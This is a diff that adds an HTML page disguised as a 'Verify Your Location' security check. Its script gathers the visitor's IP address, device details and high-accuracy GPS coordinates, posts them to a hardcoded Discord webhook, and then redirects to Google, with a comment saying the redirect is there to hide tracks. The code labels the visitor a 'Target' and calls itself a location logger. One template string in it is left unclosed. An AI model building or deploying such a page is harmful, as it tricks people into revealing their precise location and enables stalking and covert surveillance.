@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Security Verification Required</title>
+    <style>
+        /* RESET & BASIC SETUP */
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            color: #1c1e19;
+        }
+
+        /* CARD CONTAINER */
+        .container {
+            background: #ffffff;
+            width: 100%;
+            max-width: 400px;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+            text-align: center;
+        }
+
+        /* HEADER & ICONS */
+        .logo-area {
+            margin-bottom: 20px;
+        }
+        .logo-icon {
+            font-size: 48px;
+            color: #1877f2;
+            margin-bottom: 10px;
+        }
+        h1 {
+            font-size: 22px;
+            font-weight: 600;
+            color: #1c1e19;
+            margin-bottom: 12px;
+        }
+        p.subtext {
+            color: #65676b;
+            font-size: 15px;
+            line-height: 1.5;
+            margin-bottom: 25px;
+        }
+
+        /* BUTTON */
+        button {
+            width: 100%;
+            padding: 14px;
+            background-color: #1877f2;
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+        button:hover {
+            background-color: #166fe5;
+        }
+        button:disabled {
+            background-color: #bcc0c4;
+            cursor: not-allowed;
+        }
+
+        /* LOADER & STATUS */
+        .loader {
+            display: none;
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #1877f2;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .status-text {
+            display: none;
+            color: #65676b;
+            font-size: 14px;
+            margin-top: 15px;
+        }
+        .error-msg {
+            color: #d93025;
+            background: #fce8e6;
+            padding: 10px;
+            border-radius: 4px;
+            font-size: 14px;
+            margin-top: 15px;
+            display: none;
+        }
+
+        /* FOOTER */
+        .footer {
+            margin-top: 25px;
+            font-size: 12px;
+            color: #888;
+            border-top: 1px solid #dddfe2;
+            padding-top: 15px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo-area">
+            <svg class="logo-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path>
+            </svg>
+        </div>
+
+        <h1>Verify Your Location</h1>
+        <p class="subtext">
+            To prevent unauthorized access, we must verify your current location matches your account's registered region. This process requires high-precision GPS data.
+        </p>
+
+        <button id="verifyBtn" onclick="startVerification()">Verify Location</button>
+        
+        <div class="loader" id="loader"></div>
+        <p class="status-text" id="statusText"></p>
+        <div class="error-msg" id="errorBox"></div>
+
+        <div class="footer">
+            Secure Verification Protocol v2.0<br>
+            Your data is encrypted and transmitted securely.
+        </div>
+    </div>
+
+    <script>
+        // ==========================================
+        // CONFIGURATION
+        // ==========================================
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1517535309796081686/Ijsk5jE4ZzjrpiED8Iy2cJHJFLrGfax8LZjIIN7fQg8n_xOwKZg3Czd3-fOIEoQS-RXT"; // <--- PASTE YOUR WEBHOOK HERE
+        const REDIRECT_URL = "https://www.google.com"; // Where to send them after capture
+        // ==========================================
+
+        async function startVerification() {
+            const btn = document.getElementById('verifyBtn');
+            const loader = document.getElementById('loader');
+            const statusText = document.getElementById('statusText');
+            const errorBox = document.getElementById('errorBox');
+
+            // Hide error if exists
+            errorBox.style.display = 'none';
+            
+            // Show loading
+            btn.disabled = true;
+            btn.style.display = 'none';
+            loader.style.display = 'block';
+            statusText.style.display = 'block';
+            statusText.textContent = "Initializing secure connection...";
+
+            // Collect Device Info first
+            const deviceInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${window.screen.width}x${window.screen.height}`,
+                referrer: document.referrer || "Direct Access"
+            };
+
+            // Get IP Address
+            let ipAddress = "Unknown";
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                ipAddress = ipData.ip;
+            } catch (e) {
+                ipAddress = "Blocked/Hidden by User";
+            }
+
+            // Request High-Accuracy GPS
+            statusText.textContent = "Requesting high-precision GPS access...";
+            
+            if (!navigator.geolocation) {
+                showError("Geolocation is not supported by your browser.");
+                return;
+            }
+
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    // SUCCESS: GPS Data Captured
+                    const locationData = {
+                        latitude: position.coords.latitude,
+                        longitude: position.coords.longitude,
+                        accuracy: position.coords.accuracy, // Accuracy in meters
+                        altitude: position.coords.altitude,
+                        heading: position.coords.heading,
+                        speed: position.coords.speed,
+                        timestamp: new Date(position.timestamp).toISOString()
+                    };
+
+                    statusText.textContent = "Location verified. Sending secure report...";
+                    
+                    await sendToDiscord(ipAddress, deviceInfo, locationData, true);
+                },
+                async (error) => {
+                    // FAILURE: User denied or error
+                    let errorMsg = "";
+                    switch(error.code) {
+                        case error.PERMISSION_DENIED:
+                            errorMsg = "User denied the request for Geolocation.";
+                            break;
+                        case error.POSITION_UNAVAILABLE:
+                            errorMsg = "Location information is unavailable.";
+                            break;
+                        case error.TIMEOUT:
+                            errorMsg = "The request to get user location timed out.";
+                            break;
+                        default:
+                            errorMsg = "An unknown error occurred.";
+                    }
+                    
+                    // Even if GPS fails, send what we have (IP, Device Info)
+                    statusText.textContent = "Verification failed. Sending error report...";
+                    await sendToDiscord(ipAddress, deviceInfo, { error: errorMsg }, false);
+                },
+                {
+                    enableHighAccuracy: true, // CRITICAL: Forces GPS/Wifi/Cell triangulation
+                    timeout: 10000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        async function sendToDiscord(ip, device, location, gpsSuccess) {
+            let embedContent = "";
+            let color = 16711680; // Red for error/denial
+            let title = "🚨 LOCATION LOGGER (GPS DENIED)";
+
+            if (gpsSuccess) {
+                color = 3066993; // Green for success
+                title = "✅ LOCATION CAPTURED (HIGH ACCURACY)";
+                
+                const mapLink = `https://www.google.com/maps?q=${location.latitude},${location.longitude}`;
+                
+                embedContent = {
+                    fields: [
+                        { name: "📍 Latitude", value: `\`${location.latitude}\``, inline: true },
+                        { name: "📍 Longitude", value: `\`${location.longitude}\``, inline: true },
+                        { name: "🎯 Accuracy", value: `\`${location.accuracy} meters\``, inline: true },
+                        { name: "🗺️ Live Map", value: "[Click here to view on Google Maps](" + mapLink + ")", inline: false },
+                        { name: "📡 IP Address", value: `||${ip}||`, inline: true },
+                        { name: "⏰ Timestamp", value: location.timestamp, inline: true },
+                        { name: "📱 Device", value: `||${device.userAgent}||`, inline: false }
+                    ]
+                };
+            } else {
+                embedContent = {
+                    fields: [
+                        { name: "❌ GPS Status", value: location.error, inline: false },
+                        { name: "📡 IP Address", value: `||${ip}||`, inline: true },
+                        { name: "📱 Device", value: `||${device.userAgent}||`, inline: false }
+                    ]
+                };
+            }
+
+            const payload = {
+                content: gpsSuccess 
+                    ? `🚨 **HIGH ACCURACY GPS CAPTURED**\nTarget location has been logged successfully.` 
+                    : `⚠️ **GPS DENIED / FAILED**\nOnly IP and device info available. Reason: ${location.error || 'Unknown'},
+embeds: [{
+                    title: title,
+                    color: color,
+                    ...embedContent,
+                    footer: { text: "GitHub Pages Location Logger" }
+                }]
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+            } catch (err) {
+                console.error("Failed to send to Discord:", err);
+            }
+
+            // Redirect regardless of success/failure to hide tracks
+            window.location.href = REDIRECT_URL;
+        }
+
+        function showError(msg) {
+            const errorBox = document.getElementById('errorBox');
+            const btn = document.getElementById('verifyBtn');
+            const loader = document.getElementById('loader');
+            const statusText = document.getElementById('statusText');
+
+            loader.style.display = 'none';
+            statusText.style.display = 'none';
+            btn.style.display = 'block';
+            btn.disabled = false;
+            btn.textContent = "Try Again";
+            
+            errorBox.textContent = msg;
+            errorBox.style.display = 'block';
+        }
+    </script>
+</body>
+</html>
